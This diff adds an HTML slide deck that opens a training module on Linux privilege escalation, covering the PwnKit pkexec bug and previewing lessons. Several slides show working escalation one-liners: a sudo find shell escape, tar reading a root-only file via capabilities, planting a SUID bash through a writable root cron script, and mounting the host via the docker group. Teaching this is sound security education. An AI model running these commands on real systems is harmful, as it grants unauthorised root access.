@@ -1,0 +1,246 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Module 8 kickoff slides</title>
+<link rel="stylesheet" href="base.css">
+</head>
+<body>
+
+<!-- 1 · title -->
+<section class="slide t-ops">
+  <div class="cap"><span class="eyebrow">Module 08 · Kickoff</span><h1>Linux privilege<br><em>escalation</em></h1></div>
+  <pre class="term sm" style="left:120px; top:470px; width:600px"><span class="p">www-data@box:~$</span> id
+uid=33(www-data) gid=33(www-data)
+<span class="p">www-data@box:~$</span> <span class="d"># ...</span>
+<span class="r">root@box:~#</span> id
+<span class="r">uid=0(root) gid=0(root)</span></pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#person" x="880" y="600" width="150" height="300" style="--shirt:#2c3a4b"/>
+    <use href="sprites.svg#arrow" x="1070" y="640" width="270" height="81" style="--body:#3ee08f"/>
+    <use href="sprites.svg#hacker" x="1380" y="340" width="300" height="450" style="--eyes:#ff6b6b"/>
+    <use href="sprites.svg#sparkle" x="1700" y="300" width="70" height="70" style="--body:#3ee08f"/>
+  </svg>
+  <div class="lbl" style="left:955px; top:940px">nobody</div>
+  <div class="lbl red lg" style="left:1530px; top:850px">root</div>
+</section>
+
+<!-- 2 · Qualys disclosure -->
+<section class="slide t-alert">
+  <div class="cap"><span class="eyebrow">A real bug · January 2022</span><h1>A bug in <em>pkexec</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#group" x="200" y="460" width="420" height="336"/>
+    <use href="sprites.svg#magnifier" x="660" y="420" width="220" height="220" style="--body:#ff6b6b"/>
+    <use href="sprites.svg#bug" x="1200" y="390" width="380" height="380"/>
+  </svg>
+  <div class="lbl red" style="left:410px; top:860px">Qualys research team</div>
+  <div class="lbl red lg" style="left:1390px; top:860px">/usr/bin/pkexec</div>
+</section>
+
+<!-- 3 · SUID root by default -->
+<section class="slide t-alert">
+  <div class="cap"><span class="eyebrow">Why it mattered</span><h1>SUID root, <em>by default</em></h1></div>
+  <pre class="term" style="left:120px; top:400px; width:1080px"><span class="p">$</span> ls -l /usr/bin/pkexec
+-rw<span class="hl">s</span>r-xr-x 1 <span class="r">root</span> root  /usr/bin/pkexec
+<span class="d"># s = runs as the file's owner, whoever starts it</span></pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#server" x="1300" y="380" width="150" height="210"/>
+    <use href="sprites.svg#server" x="1480" y="380" width="150" height="210"/>
+    <use href="sprites.svg#server" x="1660" y="380" width="150" height="210"/>
+    <use href="sprites.svg#lock" x="1430" y="640" width="200" height="250" style="--body:#ff6b6b"/>
+  </svg>
+  <div class="lbl red" style="left:1555px; top:340px">every major distro</div>
+  <div class="lbl sm" style="left:660px; top:720px">part of polkit</div>
+</section>
+
+<!-- 4 · trusted input -->
+<section class="slide t-alert">
+  <div class="cap"><span class="eyebrow">What went wrong</span><h1>Root trusted <em>user input</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#person" x="220" y="480" width="170" height="340" style="--shirt:#2c3a4b"/>
+    <use href="sprites.svg#packet" x="470" y="560" width="260" height="156"/>
+    <use href="sprites.svg#arrow" x="760" y="600" width="300" height="90" style="--body:#ff6b6b"/>
+    <use href="sprites.svg#chip" x="1120" y="420" width="380" height="380"/>
+    <use href="sprites.svg#warn" x="1440" y="360" width="180" height="159"/>
+  </svg>
+  <div class="lbl" style="left:305px; top:880px">ordinary user</div>
+  <div class="lbl amber" style="left:600px; top:770px">crafted input</div>
+  <div class="lbl red lg" style="left:1310px; top:870px">memory corruption</div>
+</section>
+
+<!-- 5 · impact -->
+<section class="slide t-alert">
+  <div class="cap"><span class="eyebrow">The impact</span><h1>Any local user → <em>root</em></h1></div>
+  <pre class="term" style="left:120px; top:400px; width:760px"><span class="p">alice@box:~$</span> id
+uid=1000(alice)
+<span class="p">alice@box:~$</span> ./exploit
+<span class="r">#</span> id
+<span class="r">uid=0(root)</span></pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#monitor" x="1060" y="380" width="260" height="225"/>
+    <use href="sprites.svg#monitor" x="1400" y="380" width="260" height="225"/>
+    <use href="sprites.svg#monitor" x="1060" y="680" width="260" height="225"/>
+    <use href="sprites.svg#monitor" x="1400" y="680" width="260" height="225"/>
+  </svg>
+  <div class="lbl red sm" style="left:1190px; top:630px">Ubuntu</div>
+  <div class="lbl red sm" style="left:1530px; top:630px">Debian</div>
+  <div class="lbl red sm" style="left:1190px; top:930px">Fedora</div>
+  <div class="lbl red sm" style="left:1530px; top:930px">CentOS</div>
+</section>
+
+<!-- 6 · twelve years -->
+<section class="slide t-amber">
+  <div class="cap"><span class="eyebrow">Hidden in plain sight</span><h1>Not a <em>new bug</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <line x1="260" y1="720" x2="1660" y2="720" stroke="#2c3a4b" stroke-width="10" stroke-linecap="round"/>
+    <circle cx="260" cy="720" r="22" fill="#f6b44b"/>
+    <circle cx="1660" cy="720" r="22" fill="#ff6b6b"/>
+    <use href="sprites.svg#hourglass" x="1520" y="360" width="140" height="204"/>
+  </svg>
+  <div class="lbl amber" style="left:260px; top:800px">May 2009 · first version</div>
+  <div class="lbl red" style="left:1600px; top:800px">Jan 2022 · disclosed</div>
+  <div class="stat" style="left:960px; top:560px"><b>12+ yrs</b><span>on default installs</span></div>
+</section>
+
+<!-- 7 · PwnKit root cause -->
+<section class="slide t-ops">
+  <div class="cap"><span class="eyebrow">CVE-2021-4034</span><h1>PwnKit: one SUID program <em>trusted its input</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#bug" x="300" y="420" width="320" height="320"/>
+    <use href="sprites.svg#arrow" x="680" y="550" width="300" height="90" style="--body:#3ee08f"/>
+    <use href="sprites.svg#shield" x="1060" y="380" width="300" height="346" style="--body:#3ee08f"/>
+    <use href="sprites.svg#check" x="1280" y="620" width="150" height="150"/>
+  </svg>
+  <div class="lbl red lg" style="left:460px; top:820px">PwnKit</div>
+  <div class="lbl green" style="left:1210px; top:830px">patched at disclosure</div>
+</section>
+
+<!-- 8 · foothold never "just" low -->
+<section class="slide t-violet">
+  <div class="cap"><span class="eyebrow">The lesson</span><h1>Low access is <em>one bug from root</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <rect x="300" y="820" width="260" height="40" rx="8" fill="#2c3a4b"/>
+    <rect x="560" y="720" width="260" height="140" rx="8" fill="#2c3a4b"/>
+    <rect x="820" y="620" width="260" height="240" rx="8" fill="#2c3a4b"/>
+    <use href="sprites.svg#person" x="370" y="560" width="120" height="240" style="--shirt:#a78bfa"/>
+    <use href="sprites.svg#bug" x="880" y="460" width="150" height="150"/>
+    <use href="sprites.svg#hacker" x="1260" y="360" width="300" height="450" style="--eyes:#ff6b6b"/>
+  </svg>
+  <div class="lbl violet" style="left:430px; top:900px">foothold</div>
+  <div class="lbl amber" style="left:950px; top:900px">one bug</div>
+  <div class="lbl red lg" style="left:1410px; top:880px">root</div>
+</section>
+
+<!-- 9 · this module -->
+<section class="slide t-ops">
+  <div class="cap"><span class="eyebrow">This module</span><h1>From user to root — <em>misconfigurations</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#server" x="260" y="420" width="220" height="308"/>
+    <use href="sprites.svg#magnifier" x="420" y="560" width="220" height="220" style="--body:#3ee08f"/>
+    <use href="sprites.svg#gear" x="900" y="420" width="160" height="160"/>
+    <use href="sprites.svg#key" x="880" y="640" width="260" height="138"/>
+    <use href="sprites.svg#door" x="1380" y="400" width="240" height="347"/>
+  </svg>
+  <div class="lbl sm" style="left:990px; top:830px">sudo · SUID · cron · caps · docker</div>
+  <div class="lbl green lg" style="left:1500px; top:830px">root</div>
+</section>
+
+<!-- 10 · lesson 8.1 -->
+<section class="slide t-amber">
+  <div class="cap"><span class="eyebrow">Lesson 8.1</span><h1>Local <em>enumeration</em></h1></div>
+  <pre class="term sm" style="left:120px; top:390px; width:1000px"><span class="p">$</span> id; uname -a; cat /etc/os-release
+<span class="p">$</span> sudo -l
+<span class="p">$</span> find / -perm -4000 -type f 2>/dev/null
+<span class="p">$</span> getcap -r / 2>/dev/null
+<span class="p">$</span> ls -la /etc/cron* ; ps aux</pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#checklist" x="1300" y="400" width="300" height="360"/>
+  </svg>
+  <div class="lbl amber lg" style="left:1450px; top:850px">find 3 paths</div>
+</section>
+
+<!-- 11 · lesson 8.2 -->
+<section class="slide t-ops">
+  <div class="cap"><span class="eyebrow">Lesson 8.2</span><h1>SUID binaries <em>and sudo rules</em></h1></div>
+  <pre class="term sm" style="left:120px; top:400px; width:980px"><span class="p">$</span> sudo -l
+    (root) NOPASSWD: /usr/bin/find
+<span class="p">$</span> sudo find . -exec /bin/sh \; -quit
+<span class="r">#</span> whoami
+<span class="r">root</span></pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#book" x="1260" y="420" width="400" height="306"/>
+  </svg>
+  <div class="lbl green" style="left:1460px; top:800px">GTFOBins-style</div>
+</section>
+
+<!-- 12 · lesson 8.3 -->
+<section class="slide t-blue">
+  <div class="cap"><span class="eyebrow">Lesson 8.3</span><h1>Linux <em>capabilities</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#puzzle" x="1140" y="390" width="260" height="260"/>
+    <use href="sprites.svg#doc" x="1500" y="420" width="200" height="246"/>
+    <use href="sprites.svg#lock" x="1560" y="580" width="120" height="150" style="--body:#7cc8ff"/>
+  </svg>
+  <pre class="term sm" style="left:120px; top:400px; width:960px"><span class="p">$</span> getcap -r / 2>/dev/null
+/usr/bin/tar <span class="a">cap_dac_read_search=ep</span>
+<span class="p">$</span> tar -cf - /root/secret.txt | tar -xO
+<span class="b">FLAG{...}</span></pre>
+  <div class="lbl blue" style="left:1270px; top:700px">root's powers, in pieces</div>
+  <div class="lbl sm" style="left:1600px; top:800px">root-only file</div>
+</section>
+
+<!-- 13 · lesson 8.4 -->
+<section class="slide t-alert">
+  <div class="cap"><span class="eyebrow">Lesson 8.4</span><h1>Cron, writable scripts <em>and PATH</em></h1></div>
+  <pre class="term sm" style="left:120px; top:390px; width:1000px"><span class="p">$</span> cat /etc/crontab
+* * * * *  <span class="r">root</span>  /opt/backup.sh
+<span class="p">$</span> ls -l /opt/backup.sh
+-rwxrwx<span class="hl">rw</span>x 1 root root /opt/backup.sh
+<span class="p">$</span> echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> /opt/backup.sh</pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#clock" x="1440" y="380" width="280" height="280" style="--body:#ff6b6b"/>
+    <use href="sprites.svg#doc" x="1210" y="560" width="160" height="197"/>
+  </svg>
+  <div class="lbl red" style="left:1580px; top:760px">root runs your code</div>
+</section>
+
+<!-- 14 · lesson 8.5 -->
+<section class="slide t-violet">
+  <div class="cap"><span class="eyebrow">Lesson 8.5</span><h1>NFS, docker group <em>&amp; container escapes</em></h1></div>
+  <pre class="term sm" style="left:120px; top:400px; width:960px"><span class="p">$</span> id
+uid=1001(dev) groups=1001(dev),<span class="a">998(docker)</span>
+<span class="p">$</span> docker run -v /:/host -it alpine chroot /host
+<span class="r">#</span> whoami
+<span class="r">root</span></pre>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#packet" x="1220" y="420" width="240" height="144"/>
+    <use href="sprites.svg#arrow" x="1260" y="620" width="200" height="60" style="--body:#a78bfa"/>
+    <use href="sprites.svg#server" x="1520" y="440" width="180" height="252"/>
+  </svg>
+  <div class="lbl violet" style="left:1340px; top:780px">container</div>
+  <div class="lbl red" style="left:1610px; top:780px">host as root</div>
+</section>
+
+<!-- 15 · labs coming -->
+<section class="slide t-ops">
+  <div class="cap"><span class="eyebrow">Labs · in the works</span><h1>Climb to root, <em>capture the flag</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#terminal" x="140" y="380" width="700" height="485"/>
+    <use href="sprites.svg#wrench" x="980" y="440" width="200" height="200"/>
+    <use href="sprites.svg#flag" x="1340" y="400" width="240" height="320" style="--body:#3ee08f"/>
+  </svg>
+  <div class="lbl amber" style="left:1080px; top:720px">being built</div>
+  <div class="lbl green lg" style="left:1460px; top:820px">FLAG{...}</div>
+</section>
+
+<!-- 16 · outro -->
+<section class="slide t-ops">
+  <div class="cap center" style="top:300px"><span class="eyebrow">Twelve years on every box</span><h1>Find the next one<br><em>first</em></h1></div>
+  <svg class="art" viewBox="0 0 1920 1080">
+    <use href="sprites.svg#hacker" x="840" y="660" width="240" height="360"/>
+  </svg>
+  <div class="lbl solid lg" style="left:960px; top:640px">→ Open lesson 8.1</div>
+</section>
+
+</body>
+</html>
